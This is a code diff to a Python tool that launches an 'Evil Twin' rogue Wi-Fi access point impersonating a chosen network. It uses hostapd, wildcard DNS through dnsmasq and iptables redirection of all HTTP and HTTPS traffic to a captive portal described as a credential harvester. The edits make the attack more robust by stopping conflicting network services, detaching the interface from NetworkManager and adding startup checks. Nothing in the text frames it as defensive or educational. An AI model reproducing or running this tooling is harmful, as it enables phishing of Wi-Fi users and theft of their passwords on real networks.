@@ -184,17 +184,17 @@ ignore_broadcast_ssid=0
 
 def _write_dnsmasq_conf(iface: str):
     conf = f"""interface={iface}
+listen-address=192.168.4.1
 bind-interfaces
-dhcp-range=192.168.4.2,192.168.4.50,255.255.255.0,1h
+except-interface=lo
+dhcp-range=192.168.4.2,192.168.4.50,255.255.255.0,12h
 dhcp-option=3,192.168.4.1
 dhcp-option=6,192.168.4.1
 no-resolv
 no-poll
 no-hosts
-log-queries
-log-dhcp
 address=/#/192.168.4.1
-cname=localhost,localhost
+log-dhcp
 """
     with open(DNSMASQ_CONF, "w") as f:
         f.write(conf)
@@ -326,66 +326,104 @@ class PortalHandler(BaseHTTPRequestHandler):
 # ─────────────────────────────────────────────────────────────────────────────
 
 def _setup_interface(iface: str):
-    """Sets up the AP interface with a static IP."""
+    """Sets up the AP interface: fully detach from NM, flush ALL IPs, assign static IP."""
     try:
-        subprocess.run(["sudo", "ip", "link", "set", iface, "up"], capture_output=True)
-        subprocess.run(["sudo", "ip", "addr", "flush", "dev", iface], capture_output=True)
-        subprocess.run(["sudo", "ip", "addr", "add", "192.168.4.1/24", "dev", iface], capture_output=True)
+        # 1. Disconnect from any current connection & unmanage
+        subprocess.run(["sudo", "nmcli", "device", "disconnect", iface],
+                       capture_output=True, timeout=5)
+        subprocess.run(["sudo", "nmcli", "device", "set", iface, "managed", "no"],
+                       capture_output=True, timeout=5)
+        time.sleep(1.0)   # give NM time to release the interface
+
+        # 2. Down → flush ALL addresses (including any NM-assigned ones) → up
+        subprocess.run(["sudo", "ip", "link", "set",   iface, "down"],  capture_output=True)
+        subprocess.run(["sudo", "ip", "addr", "flush", "dev", iface],   capture_output=True)
+        time.sleep(0.3)
+        subprocess.run(["sudo", "ip", "link", "set",   iface, "up"],    capture_output=True)
+        time.sleep(0.5)
+
+        # 3. Assign ONLY our gateway IP
+        subprocess.run(["sudo", "ip", "addr", "add", "192.168.4.1/24", "dev", iface],
+                       capture_output=True)
+        time.sleep(0.3)
+
+        # 4. Verify only one IP is assigned
+        r = subprocess.run(["ip", "addr", "show", iface], capture_output=True, text=True)
+        if "192.168.4.1" not in r.stdout:
+            _state["last_error"] = f"IP assignment failed for {iface}"
+            return False
         return True
     except Exception as e:
         _state["last_error"] = str(e)
         return False
 
+def _kill_conflicting_services(iface: str):
+    """Kill any process that would conflict with hostapd/dnsmasq on this interface."""
+    # Kill lingering dnsmasq instances (system service may hold port 53)
+    subprocess.run(["sudo", "pkill", "-f", f"dnsmasq.*{iface}"],   capture_output=True)
+    subprocess.run(["sudo", "pkill", "-f", "dnsmasq.*scr_dnsmasq"], capture_output=True)
+    # Stop systemd-resolved if it holds port 53
+    subprocess.run(["sudo", "systemctl", "stop", "systemd-resolved"],
+                   capture_output=True, timeout=5)
+    time.sleep(0.5)
+
 def _setup_nat(iface_ap: str, iface_internet: str):
-    """Enables IP forwarding and NAT. Redirects ALL HTTP (80) and HTTPS (443)
-    from clients to our captive portal server so every web request hits the portal."""
+    """Enables IP forwarding and NAT. Redirects HTTP/HTTPS to captive portal."""
     try:
         with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
             f.write("1")
         port = str(_state["portal_port"])
-        # NAT outbound traffic to internet
+
+        # ── INPUT rules: allow DHCP + DNS + portal to reach THIS machine ──
+        # Without these, a DROP default INPUT policy would silently kill DHCP
+        subprocess.run(["sudo", "iptables", "-A", "INPUT", "-i", iface_ap,
+                        "-p", "udp", "--dport", "67", "-j", "ACCEPT"],  capture_output=True)  # DHCP server
+        subprocess.run(["sudo", "iptables", "-A", "INPUT", "-i", iface_ap,
+                        "-p", "udp", "--dport", "53", "-j", "ACCEPT"],  capture_output=True)  # DNS
+        subprocess.run(["sudo", "iptables", "-A", "INPUT", "-i", iface_ap,
+                        "-p", "tcp", "--dport", "53", "-j", "ACCEPT"],  capture_output=True)  # DNS TCP
+        subprocess.run(["sudo", "iptables", "-A", "INPUT", "-i", iface_ap,
+                        "-p", "tcp", "--dport", port, "-j", "ACCEPT"], capture_output=True)  # Portal
+        subprocess.run(["sudo", "iptables", "-A", "INPUT", "-i", iface_ap,
+                        "-p", "tcp", "--dport", "80",  "-j", "ACCEPT"], capture_output=True)  # HTTP
+
+        # ── NAT + FORWARD ────────────────────────────────────────────────
         subprocess.run(["sudo", "iptables", "-t", "nat", "-A", "POSTROUTING",
                         "-o", iface_internet, "-j", "MASQUERADE"], capture_output=True)
-        # Allow forwarding
         subprocess.run(["sudo", "iptables", "-A", "FORWARD", "-i", iface_ap,
-                        "-o", iface_internet, "-j", "ACCEPT"], capture_output=True)
-        # Redirect ALL HTTP port 80 → portal
+                        "-o", iface_internet, "-j", "ACCEPT"],     capture_output=True)
         subprocess.run(["sudo", "iptables", "-t", "nat", "-A", "PREROUTING",
                         "-i", iface_ap, "-p", "tcp", "--dport", "80",
                         "-j", "DNAT", "--to-destination",
-                        f"192.168.4.1:{port}"], capture_output=True)
-        # Redirect ALL HTTPS port 443 → portal (browser will show redirect after TLS error)
+                        f"192.168.4.1:{port}"],                     capture_output=True)
         subprocess.run(["sudo", "iptables", "-t", "nat", "-A", "PREROUTING",
                         "-i", iface_ap, "-p", "tcp", "--dport", "443",
                         "-j", "DNAT", "--to-destination",
-                        f"192.168.4.1:{port}"], capture_output=True)
-        # Block DNS to external servers — force use of our dnsmasq
-        subprocess.run(["sudo", "iptables", "-A", "FORWARD", "-i", iface_ap,
-                        "-p", "udp", "--dport", "53", "-j", "DROP"], capture_output=True)
-        subprocess.run(["sudo", "iptables", "-A", "FORWARD", "-i", iface_ap,
-                        "-p", "tcp", "--dport", "53", "-j", "DROP"], capture_output=True)
+                        f"192.168.4.1:{port}"],                     capture_output=True)
     except Exception as e:
         _state["last_error"] += f" NAT: {e}"
 
 def _teardown_nat(iface_ap: str, iface_internet: str):
     try:
         port = str(_state["portal_port"])
+        # Remove INPUT rules
+        for proto, dport in [("udp","67"),("udp","53"),("tcp","53"),("tcp",port),("tcp","80")]:
+            subprocess.run(["sudo", "iptables", "-D", "INPUT", "-i", iface_ap,
+                            "-p", proto, "--dport", dport, "-j", "ACCEPT"],
+                           capture_output=True)
+        # Remove NAT + FORWARD rules
         subprocess.run(["sudo", "iptables", "-t", "nat", "-D", "POSTROUTING",
                         "-o", iface_internet, "-j", "MASQUERADE"], capture_output=True)
         subprocess.run(["sudo", "iptables", "-t", "nat", "-D", "PREROUTING",
                         "-i", iface_ap, "-p", "tcp", "--dport", "80",
                         "-j", "DNAT", "--to-destination",
-                        f"192.168.4.1:{port}"], capture_output=True)
+                        f"192.168.4.1:{port}"],                    capture_output=True)
         subprocess.run(["sudo", "iptables", "-t", "nat", "-D", "PREROUTING",
                         "-i", iface_ap, "-p", "tcp", "--dport", "443",
                         "-j", "DNAT", "--to-destination",
-                        f"192.168.4.1:{port}"], capture_output=True)
+                        f"192.168.4.1:{port}"],                    capture_output=True)
         subprocess.run(["sudo", "iptables", "-D", "FORWARD", "-i", iface_ap,
-                        "-o", iface_internet, "-j", "ACCEPT"], capture_output=True)
-        subprocess.run(["sudo", "iptables", "-D", "FORWARD", "-i", iface_ap,
-                        "-p", "udp", "--dport", "53", "-j", "DROP"], capture_output=True)
-        subprocess.run(["sudo", "iptables", "-D", "FORWARD", "-i", iface_ap,
-                        "-p", "tcp", "--dport", "53", "-j", "DROP"], capture_output=True)
+                        "-o", iface_internet, "-j", "ACCEPT"],     capture_output=True)
     except Exception:
         pass
 
@@ -404,8 +442,8 @@ def start_evil_twin(ssid: str, channel: int = 6, iface: str = "wlan1",
                     iface_internet: str = "wlan0") -> dict:
     """
     Starts Evil Twin AP with captive portal credential harvester.
-    iface     : AP interface (needs monitor/AP capability, usually second card)
-    iface_internet: existing internet-facing interface for NAT
+    iface          : AP interface (AP-capable, usually second card)
+    iface_internet : existing internet-facing interface for NAT
     """
     global _portal_thread
     if _state["active"]:
@@ -415,32 +453,55 @@ def start_evil_twin(ssid: str, channel: int = 6, iface: str = "wlan1",
     _state["channel"]     = channel
     _state["iface"]       = iface
     _state["credentials"] = []
+    _state["last_error"]  = ""
     _state["active"]      = True
 
+    # ── Prep ──────────────────────────────────────────────────────────────────
     _write_hostapd_conf(ssid, iface, channel)
     _write_dnsmasq_conf(iface)
-    _setup_interface(iface)
+    _kill_conflicting_services(iface)   # clear the way
+    ok = _setup_interface(iface)
+    if not ok:
+        _state["active"] = False
+        return {"status": "error", "msg": f"Interface setup failed: {_state['last_error']}"}
+
     _setup_nat(iface, iface_internet)
 
-    # Start hostapd
+    # ── hostapd ───────────────────────────────────────────────────────────────
     try:
         _processes["hostapd"] = subprocess.Popen(
             ["sudo", "hostapd", HOSTAPD_CONF],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
+            stdout=subprocess.PIPE, stderr=subprocess.STDOUT
         )
+        # Give hostapd 2 seconds to start and verify it didn't immediately die
+        time.sleep(2)
+        if _processes["hostapd"].poll() is not None:
+            out, _ = _processes["hostapd"].communicate()
+            err_msg = out.decode(errors="replace")[:300] if out else "hostapd exited immediately"
+            _state["last_error"] = err_msg
+            _state["active"] = False
+            return {"status": "error", "msg": f"hostapd failed: {err_msg}"}
     except FileNotFoundError:
-        _state["last_error"] = "hostapd not found. sudo apt install hostapd"
+        _state["last_error"] = "hostapd not found. Run: sudo apt install hostapd"
+        _state["active"] = False
+        return {"status": "error", "msg": _state["last_error"]}
 
-    # Start dnsmasq
+    # ── dnsmasq ───────────────────────────────────────────────────────────────
     try:
         _processes["dnsmasq"] = subprocess.Popen(
             ["sudo", "dnsmasq", "-C", DNSMASQ_CONF, "--no-daemon"],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
+            stdout=subprocess.PIPE, stderr=subprocess.STDOUT
         )
+        time.sleep(0.8)
+        if _processes["dnsmasq"].poll() is not None:
+            out, _ = _processes["dnsmasq"].communicate()
+            err_msg = out.decode(errors="replace")[:200] if out else "dnsmasq exited immediately"
+            _state["last_error"] += f" | dnsmasq: {err_msg}"
+            # dnsmasq failure is non-fatal — AP may still work
     except FileNotFoundError:
-        _state["last_error"] += " | dnsmasq not found. sudo apt install dnsmasq"
+        _state["last_error"] += " | dnsmasq not found. Run: sudo apt install dnsmasq"
 
-    # Start captive portal HTTP server
+    # ── Captive portal HTTP server ────────────────────────────────────────────
     _portal_thread = threading.Thread(target=_portal_server_thread, daemon=True)
     _portal_thread.start()
 
@@ -449,7 +510,8 @@ def start_evil_twin(ssid: str, channel: int = 6, iface: str = "wlan1",
         "ssid":    ssid,
         "channel": channel,
         "iface":   iface,
-        "portal":  f"http://192.168.4.1:{_state['portal_port']}"
+        "portal":  f"http://192.168.4.1:{_state['portal_port']}",
+        "warning": _state["last_error"] or None
     }
 
 def stop_evil_twin(iface_internet: str = "wlan0") -> dict:
@@ -463,7 +525,18 @@ def stop_evil_twin(iface_internet: str = "wlan0") -> dict:
                 try: proc.kill()
                 except Exception: pass
             _processes[name] = None
+
     _teardown_nat(_state["iface"], iface_internet)
+
+    # Re-enable systemd-resolved
+    subprocess.run(["sudo", "systemctl", "start", "systemd-resolved"],
+                   capture_output=True, timeout=5)
+
+    # Return interface back to NetworkManager
+    iface = _state.get("iface", "wlan1")
+    subprocess.run(["sudo", "nmcli", "device", "set", iface, "managed", "yes"],
+                   capture_output=True, timeout=5)
+
     return {"status": "stopped", "credentials_captured": len(_state["credentials"])}
 
 # ─────────────────────────────────────────────────────────────────────────────
@@ -473,3 +546,4 @@ def is_active():          return _state["active"]
 def get_credentials():    return _state["credentials"]
 def get_state():          return _state
 def has_new_cred():       return len(_state["credentials"]) > 0
+
